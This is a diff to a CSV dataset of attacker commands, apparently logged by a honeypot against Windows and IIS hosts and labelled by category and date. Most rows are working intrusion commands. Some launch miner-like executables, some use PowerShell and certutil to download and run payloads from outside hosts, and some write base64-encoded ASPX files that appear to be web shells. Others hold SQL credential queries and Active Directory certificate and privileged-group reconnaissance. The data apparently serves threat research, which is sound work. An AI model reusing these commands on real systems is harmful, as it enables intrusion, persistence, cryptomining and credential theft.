 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w6df6c.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w728cb.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w73744.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w75102.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7736f.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w77d72.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w77de0.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
@@ -8462,6 +8473,7 @@ C:inetpubwwwrootgp16.exe -h,other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7d585.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7e21d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7e22d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7eddc.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7f2e5.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7f31e.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w82d5a.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
@@ -8479,6 +8491,7 @@ C:inetpubwwwrootgp16.exe -h,other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w94a56.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w94f85.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w952f0.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w95381.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w9769b.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w98b80.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w9ead0.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
@@ -8493,10 +8506,13 @@ C:inetpubwwwrootgp16.exe -h,other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa8e92.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa90cb.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa97b2.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa9b0c.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wab49b.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wabfd9.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wadf9d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wb23fc.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wb3831.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wb7513.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wb7d68.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wb9786.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wb9b05.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
@@ -9340,9 +9356,11 @@ dir C:\inetpub\wwwroot\bin,discovery,1,1,2026-12-27,2026-12-27,canned
 dir C:\inetpub\wwwroot\bin /b > C:\Windows\Temp\o_l7c4oh.txt 2>&1,discovery,1,1,2026-12-25,2026-12-25,canned
 dir C:\inetpub\wwwroot\dn.aspx,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\inetpub\wwwroot\dn2.aspx C:\inetpub\wwwroot\dn.aspx,discovery,1,1,2026-12-28,2026-12-28,canned
+dir C:\inetpub\wwwroot\g*.b64 C:\inetpub\wwwroot\dn*.aspx,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\inetpub\wwwroot\g.b64,discovery,1,1,2026-12-27,2026-12-27,canned
 dir C:\inetpub\wwwroot\getfile*.aspx,discovery,1,1,2026-12-27,2026-12-27,canned
 dir C:\inetpub\wwwroot\hw*,discovery,1,1,2026-12-27,2026-12-27,canned
+dir C:\inetpub\wwwroot\m4.txt,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\inetpub\wwwroot\s?.txt,discovery,1,1,2026-12-27,2026-12-27,canned
 dir C:\inetpub\wwwroot\s?.txt </dev/null,discovery,1,1,2026-12-27,2026-12-27,canned
 dir C:\inetpub\wwwroot\t9.txt C:\inetpub\wwwroot\s1.txt,discovery,1,1,2026-12-27,2026-12-27,canned
@@ -9614,6 +9632,7 @@ echo BxgODhKBLB0FEYO8HQUdBRKDVAgOEoDEEoEkEoCkEoDwEoDcHQUOHQUdBR0FFRKAlQEODg4SgPQ
 echo C3IdTABwKGEAAAoqKNoAAAYsCCgnAwAGCiscKNkAAAYmKCcDAAYKKPkAAAYmKwgSACjtAAAGDH4fAAAKEwRyPS8AcBMIEgcRCG8pAAAK0X1yBQAEEgcRCG8pAAAKF1jRfXMFAAQSBxEIfXQFAAQGEgcSASjuAAAGDAgsLggo8AAABhMLEQtzJQAACm90AAAKEwxyxkwAcBELjIQAAAERDChyAAAK3TkBAAASCf4VEwEAAhI,other,1,1,2026-12-27,2026-12-27,canned
 echo CHK & whoami 2>&1,discovery,1,1,2026-12-27,2026-12-27,canned
 echo CLEARED,other,1,1,2026-12-27,2026-12-27,canned
+echo COMPUTERNAME=%COMPUTERNAME%,other,1,1,2026-12-28,2026-12-28,canned
 echo CR0JCQkJAh0JCwIJBAcCCwkGBwMSDAsJCAcEEgwLCRIMIAcXCQgJCQgIEgwSDB0JCAgJCx0SDAsLCQkICwkLHRIMCQcGCBIMCQkJCQgHBQgSDAkJCQYHAxIMCQsgBw4PCQ8JDwlFHQlFHQlFHQkPCQ8JDwkPCQ8JCw8JDwkiBw8PCQ8JDwlFHQlFHQlFHQkPCQ8JDwkPCQ8JDwkLDwkPCSYHFR0JCQ8JDwlFHQlFHQkPCQ8,other,1,1,2026-12-27,2026-12-27,canned
 echo CcYAGiwAAAETMBYA3gAAACIAABECb3UCAAZvngEABhZvigAACm88AgAGb+gCAAYWb4sAAAoKAm91AgAGb54BAAYWb4oAAApvOgIABgsCb3MCAAYWb4wAAAoMAm91AgAGb54BAAYWb4oAAApvOAIABm++AQAGDQJvdQIABm+eAQAGFm+KAAAKbzgCAAZvvAEABhMEAxeNiQAAASUWHyydb40AAAoTBRYTBis+EQURBpoTBwY,other,1,1,2026-12-27,2026-12-27,canned
 echo CigMBgAGAigRBgAGjPgAAAIYjPgAAAIofgEACiwwAgIoCwYABgsSASgsAgAKLQsSAv4VWwAAGwgrDxIBKDgDAAoeWGhzNwMACigMBgAGAigJBgAGCxIBKCwCAAotGQICKBUGAAZvKQAAChhaaHM3AwAKKAoGAAYCKA0GAAYLEgEoLAIACi0ZAgIoEwYABm8pAAAKGFpoczcDAAooDgYABgIoDwYABgsSASgsAgAKOpkAAAA,other,1,1,2026-12-27,2026-12-27,canned
@@ -10086,6 +10105,7 @@ hostname > C:\Windows\Temp\o_ezjxqo.txt 2>&1,discovery,1,1,2026-12-25,2026-12-25
 hostname > C:\Windows\Temp\o_sjbu1f.txt 2>&1,discovery,1,1,2026-12-25,2026-12-25,canned
 if exist C:\Windows\System32\vcruntime140.dll echo FOUND > C:\Windows\Temp\nc0d45959.txt 2>&1,other,1,1,2026-12-25,2026-12-25,canned
 if exist C:\Windows\Temp\np.exe echo FOUND > C:\Windows\Temp\nc62debd7.txt 2>&1,other,1,1,2026-12-25,2026-12-25,canned
+if exist C:\inetpub\wwwroot\g.b64 (echo YES) else (echo NO),other,1,1,2026-12-28,2026-12-28,canned
 ipconfig | findstr IPv4,discovery,1,1,2026-12-27,2026-12-27,canned
 "md C:\Users\Public\ado\Temp2 2>nul & certutil -urlcache -f http://leathercares.com/zdl/w3_mcbuilder.exe C:\Users\Public\ado\Temp2\mcbuilder.exe & certutil -urlcache -f http://leathercares.com/zdl/w3_mrmcoreR.dll C:\Users\Public\ado\Temp2\mrmcoreR.dll & wmic process call create ""cmd /c cd /d C:\Users\Public\ado\Temp2 & .\mcbuilder.exe leathercares.com 443 NIcbiUZy.jpg nVSZQBC9fEIzCz3w7lkORozmj1m61SYo > p.txt 2>&1""",download,1,1,2026-12-24,2026-12-24,canned
 "md C:\Users\Public\ado\Temp2 2>nul & powershell -NoProfile -EncodedCommand JABQAHIAbwBnAHIAZQBzAHMAUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9AFsATgBlAHQALgBTAGUAYwB1AHIAaQB0AHkAUAByAG8AdABvAGMAbwBsAFQAeQBwAGUAXQA6ADoAVABsAHMAMQAyADsAWwBOAGUAdAAuAFcAZQBiAFIAZQBxAHUAZQBzAHQAXQA6ADoARABlAGYAYQB1AGwAdABXAGUAYgBQAHIAbwB4AHkAPQAkAG4AdQBsAGwAOwAkAHcAPQBOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7AHQAcgB5AHsAJAB3AC4ARABvAHcAbgBsAG8AYQBkAEYAaQBsAGUAKAAnAGgAdAB0AHAAOgAvAC8AbABlAGEAdABoAGUAcgBjAGEAcgBlAHMALgBjAG8AbQAvAHoAZABsAC8AdwAzAF8AbQBjAGIAdQBpAGwAZABlAHIALgBlAHgAZQAnACwAJwBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAGEAZABvAFwAVABlAG0AcAAyAFwAbQBjAGIAdQBpAGwAZABlAHIALgBlAHgAZQAnACkAOwAkAHcALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwBsAGUAYQB0AGgAZQByAGMAYQByAGUAcwAuAGMAbwBtAC8AegBkAGwALwB3ADMAXwBtAHIAbQBjAG8AcgBlAFIALgBkAGwAbAAnACwAJwBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAGEAZABvAFwAVABlAG0AcAAyAFwAbQByAG0AYwBvAHIAZQBSAC4AZABsAGwAJwApADsAJwBQAEQAWAAgACcAKwAoACgATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAEYAaQBsAGUASQBuAGYAbwAoACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABhAGQAbwBcAFQAZQBtAHAAMgBcAG0AYwBiAHUAaQBsAGQAZQByAC4AZQB4AGUAJwApACkALgBMAGUAbgBnAHQAaAApACsAJwAvACcAKwAoACgATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAEYAaQBsAGUASQBuAGYAbwAoACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABhAGQAbwBcAFQAZQBtAHAAMgBcAG0AcgBtAGMAbwByAGUAUgAuAGQAbABsACcAKQApAC4ATABlAG4AZwB0AGgAKQB9AGMAYQB0AGMAaAB7ACcAUABEAEUAUgBSACAAJwArACQAXwAuAEUAeABjAGUAcAB0AGkAbwBuAC4ATQBlAHMAcwBhAGcAZQB9AA== & wmic process call create ""cmd /c cd /d C:\Users\Public\ado\Temp2 & .\mcbuilder.exe leathercares.com 443 NIcbiUZy.jpg nVSZQBC9fEIzCz3w7lkORozmj1m61SYo > p.txt",execution,1,1,2026-12-24,2026-12-24,canned
@@ -10172,8 +10192,13 @@ ping -n 1 c9mexo.nyu9.com 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 ping -n 3 <honeypot>,other,1,1,2026-12-27,2026-12-27,canned
 "powershell -Command ""$b=[Convert]::FromBase64String('aGVsbG8xMjM='); [IO.File]::WriteAllBytes('C:\inetpub\wwwroot\w3.bin',$b); (Get-Item C:\inetpub\wwwroot\w3.bin).Length""",other,1,1,2026-12-28,2026-12-28,canned
 "powershell -Command ""$g=Get-Content C:\inetpub\wwwroot\g.b64 -Raw; $g.Substring(0,80); $g.Length""",other,1,1,2026-12-28,2026-12-28,canned
+"powershell -Command ""[IO.File]::ReadAllText('C:\Windows\Temp\t1.b64').Length""",other,1,1,2026-12-28,2026-12-28,canned
 "powershell -Command ""[IO.File]::WriteAllBytes('C:\inetpub\wwwroot\dn.aspx',[Convert]::FromBase64String('PCVAIFBhZ2UgTGFuZ3VhZ2U9IkMjIiBWYWxpZGF0ZVJlcXVlc3Q9ImZhbHNlIiBFbmFibGVWaWV3U3RhdGU9ImZhbHNlIiAlPgo8c2NyaXB0IHJ1bmF0PSJzZXJ2ZXIiPgpwcm90ZWN0",other,1,1,2026-12-28,2026-12-28,canned
 "powershell -Command ""[IO.File]::WriteAllBytes('C:\inetpub\wwwroot\dn2.aspx',[Convert]::FromBase64String('PCVAIFBhZ2UgTGFuZ3VhZ2U9IkMjIiBWYWxpZGF0ZVJlcXVlc3Q9ImZhbHNlIiBFbmFibGVWaWV3U3RhdGU9ImZhbHNlIiAlPgo8c2NyaXB0IHJ1bmF0PSJzZXJ2ZXIiPgp2b2lkIFc",other,1,1,2026-12-28,2026-12-28,canned
+"powershell -Command ""[IO.File]::WriteAllBytes('C:\inetpub\wwwroot\dn3.aspx',[Convert]::FromBase64String('PCVAIFBhZ2UgTGFuZ3VhZ2U9IkMjIiBWYWxpZGF0ZVJlcXVlc3Q9ImZhbHNlIiBFbmFibGVWaWV3U3RhdGU9ImZhbHNlIiAlPgo8c2NyaXB0IHJ1bmF0PSJzZXJ2ZXIiPgp2b2lkIFc",other,1,1,2026-12-28,2026-12-28,canned
+"powershell -Command ""[IO.File]::WriteAllBytes('C:\inetpub\wwwroot\dn4.aspx',[Convert]::FromBase64String('PCVAIFBhZ2UgTGFuZ3VhZ2U9IkMjIiBWYWxpZGF0ZVJlcXVlc3Q9ImZhbHNlIiBFbmFibGVWaWV3U3RhdGU9ImZhbHNlIiAlPgo8c2NyaXB0IHJ1bmF0PSJzZXJ2ZXIiPgp2b2lkIFc",other,1,1,2026-12-28,2026-12-28,canned
+"powershell -Command ""[IO.File]::WriteAllBytes('C:\inetpub\wwwroot\dn5.aspx',[Convert]::FromBase64String('PCVAIFBhZ2UgTGFuZ3VhZ2U9IkMjIiBWYWxpZGF0ZVJlcXVlc3Q9ImZhbHNlIiBFbmFibGVWaWV3U3RhdGU9ImZhbHNlIiAlPgo8c2NyaXB0IHJ1bmF0PSJzZXJ2ZXIiPgp2b2lkIFc",other,1,1,2026-12-28,2026-12-28,canned
+"powershell -Command ""[IO.File]::WriteAllBytes('C:\inetpub\wwwroot\dn6.aspx',[Convert]::FromBase64String('PCVAIFBhZ2UgTGFuZ3VhZ2U9IkMjIiBWYWxpZGF0ZVJlcXVlc3Q9ImZhbHNlIiBFbmFibGVWaWV3U3RhdGU9ImZhbHNlIiAlPgo8c2NyaXB0IHJ1bmF0PSJzZXJ2ZXIiPgpwcm90ZWN",other,1,1,2026-12-28,2026-12-28,canned
 "powershell -Command ""[IO.File]::WriteAllText('C:\inetpub\wwwroot\w2.txt','psok')""",other,1,1,2026-12-28,2026-12-28,canned
 "powershell -NoP -Command ""$PSVersionTable.CLRVersion.ToString()""",other,1,1,2026-12-27,2026-12-27,canned
 "powershell -NoP -Command ""$a=[Reflection.Assembly]::LoadFile('C:\Windows\Temp\h.dll'); $e=$a.EntryPoint; $e.Invoke($null, @(,[string[]]@()))""",other,1,1,2026-12-27,2026-12-27,llm
@@ -10213,6 +10238,7 @@ ping -n 3 <honeypot>,other,1,1,2026-12-27,2026-12-27,canned
 "powershell -NoP -Command ""try{$c=New-Object System.Data.SqlClient.SqlConnection('Server=DEN-SQL-01;Database=Intranet;User Id=svcsqlagent;Password=[redacted]');$c.Open();$q=$c.CreateCommand();$q.CommandTimeout=25;$q.CommandText='SELECT sc.name+''.''+t.name, c.name FROM sys.tables t JOIN sys.columns c ON c.object_id=t.object_id JOIN sys.schemas sc ON sc.schema_id=t.schema_id WHERE (t.name LIKE ''%smtp%'' OR t.name LIKE ''%mail%'' OR t.name LIKE ''%sendgrid%'' OR t.name LIKE ''%mandrill%'') AND c.system_type_id IN (167,175,231,239,35,99)';$rd=$q.ExecuteReader();do{while($rd.Read()){$l='';for($i=0;$i -lt $rd.FieldCount;$i++){$l+=[string]$rd.GetValue($i)+' | '};Write-Output $l}}while($rd.NextResult());$rd.Close();$c.Close()}catch{Write-Output ('ERR: '+$_.Exception.Message)}""",other,1,1,2026-12-28,2026-12-28,canned
 "powershell -NoP -EP Bypass -C ""IEX((New-Object Net.WebClient).DownloadString('http://95.214.181.8:80/w.ps1'))""",download,1,1,2026-12-25,2026-12-25,canned
 "powershell -NoP -EP Bypass -C ""IEX(New-Object Net.WebClient).DownloadString('http://95.214.181.8:18089/job.ps1')""",download,1,1,2026-12-25,2026-12-25,canned
+"powershell -NoP -EP Bypass -Command ""iex((New-Object Net.WebClient).DownloadString('https://cdn.showopenai.com/km_lite.ps1'))""",download,1,1,2026-12-28,2026-12-28,canned
 powershell -NoP -EP Bypass -EncodedCommand aQBlAHgAKAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AOQA1AC4AMgAxADQALgAxADgAMQAuADgALwBsAGEAbgBfAHMAdQBiAGEAZwBlAG4AdAAuAHAAcwAxACcAKQApAA==,other,1,1,2026-12-27,2026-12-27,canned
 "powershell -NoProfile -Command ""$ErrorActionPreference='Continue'; try { Add-Type -TypeDefinition 'public class T1 { public static string Hi() { return ""HI-ADD-TYPE""; } }' -ErrorAction Stop; Write-Output ([T1]::Hi()) } catch { Write-Output ('E: ' + $_.Exception.Message) }""",other,1,1,2026-12-27,2026-12-27,canned
 "powershell -NoProfile -Command ""$ErrorActionPreference='SilentlyContinue'$dc='DEN-DC-01.<honeypot>'$cred=New-Object System.Management.Automation.PSCredential('<honeypot>\svcsqlagent',(ConvertTo-SecureString '<canary>' -AsPlainText -Force))function DE($p){ New-Object System.DirectoryServices.DirectoryEntry($p,'<honeypot>\svcsqlagent','<canary>') }$cfg='CN=Configuration,DC=<honeypot>,DC=local'$c=DE ('LDAP://'+$dc+'/'+$cfg)$ch=@(); foreach($x in $c.Children){ $ch += $x.Name }Write-Output ('CFGCH=' + $ch.Count + ' :: ' + ($ch -join ','))$pks=DE ('LDAP://'+$dc+'/CN=Public Key Services,CN=Services,CN=Configuration,DC=<honeypot>,DC=local')$ch2=@(); foreach($x in $pks.Children){ $ch2 += $x.Name }Write-Output ('PKSCH=' + ($ch2 -join ','))$es=New-Object System.DirectoryServices.DirectorySearcher((DE ('LDAP://'+$dc+'/CN=Enrollment Services,CN=Public Key Services,CN=Services,CN=Configuration,DC=<honeypot>,DC=local')))$es.Filter='(objectClass=pKIEnrollmentService)'; $es.PageSize=20foreach($o in $es.FindAll()){ Write-Output ('CA ' + $o.Properties['name'][0] + ' | ' + $o.Properties['dnshostname'][0] + ' | ' + $o.Properties['certificatetemplates'] -join ',') }$ts=New-Object System.DirectoryServices.DirectorySearcher((DE ('LDAP://'+$dc+'/CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=<honeypot>,DC=local')))$ts.Filter='(objectClass=pKICertificateTemplate)'; $ts.PageSize=200$tl=$ts.FindAll(); Write-Output ('TPLS=' + $tl.Count)foreach($o in $tl){ $nf=''; if($o.Properties['mspki-certificate-name-flag']){$nf=$o.Properties['mspki-certificate-name-flag'][0]} $ea=''; if($o.Properties['mspki-enrollment-flag']){$ea=$o.Properties['mspki-enrollment-flag'][0]} $eku=''; if($o.Properties['pkiextendedkeyusage']){$eku=($o.Properties['pkiextendedkeyusage'] -join ',')} $acl=''; if($o.Properties['ntsecuritydescriptor']){$acl='y'} Write-Output ('TPL ' + $o.Properties['name'][0] + ' | nf=' + $nf + ' | ef=' + $ea + ' | eku=' + $eku)}$d=DE ('LDAP://'+$dc+'/DC=<honeypot>,DC=local')$gs=New-Object System.DirectoryServices.DirectorySearcher($d)$gs.Filter='(objectClass=group)'; $gs.PageSize=200foreach($o in $gs.FindAll()){ $m=@(); if($o.Properties['member']){ $m=$o.Properties['member'] } if($m.Count -gt 0 -and $o.Properties['name'][0] -match 'Admin|Exec|Support|Access|Veeam|Infra|Security|Help|Ops|Backup'){ Write-Output ('G ' + $o.Properties['name'][0] + ' :: ' + (($m | ForEach-Object { ($_ -split ',')[0] -replace 'CN=','' }) -join ',')) }}$us=New-Object System.DirectoryServices.DirectorySearcher($d)$us.Filter='(&(objectClass=user)(!(objectClass=computer))(servicePrincipalName=*))'; $us.PageSize=100foreach($o in $us.FindAll()){ Write-Output ('USPN ' + $o.Properties['samaccountname'][0] + ' :: ' + ($o.Properties['serviceprincipalname'] -join ',')) }$maq=DE ('LDAP://'+$dc+'/DC=<honeypot>,DC=local'); $maq.RefreshCache()Write-Output ('MAQ=' + $maq.Properties['ms-ds-machineaccountquota'][0] + ' SIGN=' +",discovery,1,1,2026-12-27,2026-12-27,canned
@@ -10847,7 +10873,10 @@ taskkill /F /PID 10064 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 10212 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 10324 /PID 4896 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 10364 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /F /PID 10596 /PID 12284 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /F /PID 10720 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 10952 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /F /PID 11124 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11156 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11168 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11188,other,1,1,2026-12-27,2026-12-27,canned
@@ -10856,7 +10885,6 @@ taskkill /F /PID 11320 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11496 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 12004 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 12036 /PID 7232 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
-taskkill /F /PID 12036 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 12072 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 12204 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 12256 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -10868,6 +10896,7 @@ taskkill /F /PID 4892 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 4932 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 5240 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 5268 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /F /PID 5312 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 5324 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 5428 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 5516 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -10892,11 +10921,13 @@ taskkill /F /PID 7476 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 7508 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 7560 /PID 9648 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 7568 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
